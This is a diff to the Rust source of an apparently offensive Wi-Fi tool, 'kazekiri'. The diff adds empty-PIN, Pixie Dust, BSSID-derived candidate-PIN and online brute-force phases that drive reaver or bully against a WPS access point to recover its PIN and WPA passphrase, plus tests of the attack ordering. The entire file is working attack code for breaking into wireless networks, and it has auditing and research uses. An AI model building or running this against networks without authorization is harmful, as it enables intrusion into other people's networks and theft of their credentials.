@@ -3,14 +3,18 @@
 use anyhow::{bail, Result};
 use serde::Serialize;
 
-use crate::{process, tools};
+use crate::{pins, process, tools, vendor};
 
 /// How a WPS attack is carried out.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
 #[serde(rename_all = "snake_case")]
 pub enum Method {
+    /// Test an empty/null PIN (zero-cost, before Pixie).
+    EmptyPin,
     /// Offline Pixie Dust: collect M1-M3, crack the PIN via pixiewps.
     Pixie,
+    /// Computed candidate PINs from the BSSID (vendor-prioritised).
+    CandidatePin,
     /// Online PIN: prove a PIN (or brute the 11k space) against the AP.
     OnlinePin,
 }
@@ -24,7 +28,7 @@ pub enum Engine {
 }
 
 /// What the available tools can do, probed at runtime.
-#[derive(Debug, Clone, Copy)]
+#[derive(Debug, Clone, Copy, Serialize)]
 pub struct Capabilities {
     pub reaver: bool,
     pub reaver_pixie: bool,
@@ -47,6 +51,17 @@ pub struct WpsConfig {
     pub pixie: bool,
     /// Force the bully engine even if reaver is available.
     pub force_bully: bool,
+    /// Skip the computed-candidate-PIN phase.
+    pub no_pin_prediction: bool,
+    /// Cap the number of candidate PINs tested (important against locking APs).
+    pub pin_limit: Option<u32>,
+    /// Target SSID (if known); enables tier 4 SSID-pattern PIN matching.
+    pub essid: Option<String>,
+    /// Vendor name override; enables tier 5 vendor-specific PINs. Falls back
+    /// to OUI lookup if `None`.
+    pub vendor: Option<String>,
+    /// Model string (e.g. from WSC probe); enables tier 1 model-exact PINs.
+    pub model: Option<String>,
 }
 
 /// Result of an attack (or of the whole run).
@@ -80,14 +95,20 @@ pub fn choose_engine(cfg: &WpsConfig, caps: &Capabilities) -> Result<Engine> {
 }
 
 /// Build the cheapest-first method order for this run.
+/// The candidate-PIN phase is a sub-loop inside `run()`, represented here as a
+/// single `CandidatePin` entry so explain_plan can show it.
 pub fn plan(cfg: &WpsConfig, engine: Engine, caps: &Capabilities) -> Vec<Method> {
     let pixie_ok = match engine {
         Engine::Reaver => caps.reaver_pixie,
         Engine::Bully => true, // bully -d always offers Pixie Dust
     };
     let mut methods = Vec::new();
+    methods.push(Method::EmptyPin);
     if cfg.pixie && pixie_ok {
         methods.push(Method::Pixie);
+    }
+    if !cfg.no_pin_prediction {
+        methods.push(Method::CandidatePin);
     }
     methods.push(Method::OnlinePin);
     methods
@@ -109,6 +130,17 @@ pub fn run(cfg: &WpsConfig) -> Result<Outcome> {
     };
 
     for method in methods {
+        match method {
+            Method::CandidatePin => {
+                // Sub-loop: test computed candidates one by one.
+                if run_candidate_phase(cfg, engine, &mut outcome)? {
+                    break;
+                }
+                continue;
+            }
+            Method::EmptyPin | Method::Pixie | Method::OnlinePin => {}
+        }
+
         let (bin, args) = match engine {
             Engine::Reaver => ("reaver", tools::reaver::argv(cfg, method)),
             Engine::Bully => ("bully", tools::bully::argv(cfg, method)),
@@ -144,6 +176,89 @@ pub fn run(cfg: &WpsConfig) -> Result<Outcome> {
     Ok(outcome)
 }
 
+/// Run the computed-candidate-PIN sub-phase via reaver single-attempt runs.
+/// Returns `true` if a PIN succeeded (caller should stop).
+fn run_candidate_phase(cfg: &WpsConfig, engine: Engine, outcome: &mut Outcome) -> Result<bool> {
+    // Use wifit3 6-tier ordering when context is available; fall back to the
+    // WPSPin suggest table + vendor reorder when it isn't.
+    let mut candidates = pins::generate_tiered(
+        &cfg.bssid,
+        cfg.essid.as_deref(),
+        cfg.vendor.as_deref(),
+        cfg.model.as_deref(),
+    );
+
+    if candidates.is_empty() {
+        // Tiered returned nothing — fall back to old path.
+        candidates = pins::generate_suggested(&cfg.bssid);
+        if candidates.is_empty() {
+            candidates = pins::generate_all(&cfg.bssid);
+        }
+        // Vendor-based reordering for the fallback path.
+        if let Some((_, bytes)) = pins::parse_bssid(&cfg.bssid) {
+            let oui = [bytes[0], bytes[1], bytes[2]];
+            let vend = vendor::lookup(&oui);
+            vendor::reorder_by_vendor(&mut candidates, vend);
+        }
+    }
+
+    if candidates.is_empty() {
+        return Ok(false);
+    }
+
+    let limit = cfg.pin_limit.map_or(candidates.len(), |n| n as usize);
+
+    for cand in candidates.iter().take(limit) {
+        // Skip empty PIN here — it was already tested as Method::EmptyPin.
+        if cand.pin.is_empty() {
+            continue;
+        }
+
+        let args = match engine {
+            Engine::Reaver => tools::reaver::argv_candidate(cfg, &cand.pin),
+            Engine::Bully => tools::bully::argv_candidate(cfg, &cand.pin),
+        };
+        let bin = match engine {
+            Engine::Reaver => "reaver",
+            Engine::Bully => "bully",
+        };
+        eprintln!(
+            "[kazekiri] candidate {} ({}): {} {}",
+            cand.pin,
+            cand.source,
+            bin,
+            args.join(" ")
+        );
+
+        let text = process::run_streaming(bin, &args)?;
+        let parsed = match engine {
+            Engine::Reaver => tools::reaver::parse(&text),
+            Engine::Bully => tools::bully::parse(&text),
+        };
+
+        outcome.method = Some(Method::CandidatePin);
+        if parsed.essid.is_some() {
+            outcome.essid.clone_from(&parsed.essid);
+        }
+        if parsed.pin.is_some() {
+            outcome.pin.clone_from(&parsed.pin);
+        }
+        if parsed.psk.is_some() {
+            outcome.psk.clone_from(&parsed.psk);
+        }
+        if parsed.locked {
+            outcome.locked = true;
+            eprintln!("[kazekiri] AP locked during candidate phase, backing off");
+            return Ok(false);
+        }
+        if parsed.success {
+            outcome.success = true;
+            return Ok(true);
+        }
+    }
+    Ok(false)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -156,6 +271,11 @@ mod tests {
             pin: None,
             pixie,
             force_bully,
+            no_pin_prediction: false,
+            pin_limit: None,
+            essid: None,
+            vendor: None,
+            model: None,
         }
     }
 
@@ -200,7 +320,7 @@ mod tests {
     }
 
     #[test]
-    fn plan_is_pixie_then_pin_when_supported() {
+    fn plan_full_chain() {
         let caps = Capabilities {
             reaver: true,
             reaver_pixie: true,
@@ -208,7 +328,12 @@ mod tests {
         };
         assert_eq!(
             plan(&cfg(true, false), Engine::Reaver, &caps),
-            vec![Method::Pixie, Method::OnlinePin]
+            vec![
+                Method::EmptyPin,
+                Method::Pixie,
+                Method::CandidatePin,
+                Method::OnlinePin,
+            ]
         );
     }
 
@@ -221,7 +346,22 @@ mod tests {
         };
         assert_eq!(
             plan(&cfg(true, false), Engine::Reaver, &caps),
-            vec![Method::OnlinePin]
+            vec![Method::EmptyPin, Method::CandidatePin, Method::OnlinePin]
+        );
+    }
+
+    #[test]
+    fn plan_skips_candidates_when_disabled() {
+        let caps = Capabilities {
+            reaver: true,
+            reaver_pixie: true,
+            bully: false,
+        };
+        let mut c = cfg(true, false);
+        c.no_pin_prediction = true;
+        assert_eq!(
+            plan(&c, Engine::Reaver, &caps),
+            vec![Method::EmptyPin, Method::Pixie, Method::OnlinePin]
         );
     }
 }
